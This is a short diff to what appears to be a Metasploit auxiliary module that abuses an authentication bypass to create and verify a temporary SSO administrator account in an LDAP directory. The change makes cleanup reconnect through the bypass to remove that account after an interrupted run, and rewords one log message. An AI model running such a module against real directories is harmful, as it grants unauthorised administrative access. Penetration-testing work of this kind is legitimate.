@@ -254,7 +254,9 @@ class MetasploitModule < Msf::Auxiliary
       print_good('Verified the temporary SSO administrator account') if datastore['DELETE_CREDS']
     ensure
       if (created || creation_pending) && (datastore['DELETE_CREDS'] || !complete)
-        cleanup_succeeded = cleanup_created_account(ldap, context, account, membership_attempted, reconnect: creation_pending)
+        # An interrupted operation may have committed before its reply was lost.
+        # Reconcile on a fresh connection even when the account Add was acknowledged.
+        cleanup_succeeded = cleanup_created_account(ldap, context, account, membership_attempted, reconnect: !complete)
       end
     end
 
@@ -322,7 +324,7 @@ class MetasploitModule < Msf::Auxiliary
   def cleanup_created_account(ldap, context, account, membership_attempted, reconnect: false)
     return remove_created_account(ldap, context[:group_dn], account, membership_attempted) unless reconnect
 
-    vprint_status("Reconnecting to reconcile the interrupted creation of #{account[:dn]}")
+    vprint_status("Reconnecting to reconcile the interrupted provisioning of #{account[:dn]}")
     with_bypass do |recovery, result|
       unless result[:check] == Exploit::CheckCode::Vulnerable && result[:base_dn].casecmp?(context[:base_dn])
         raise DirectoryError, 'A privileged connection to the original naming context could not be recovered'
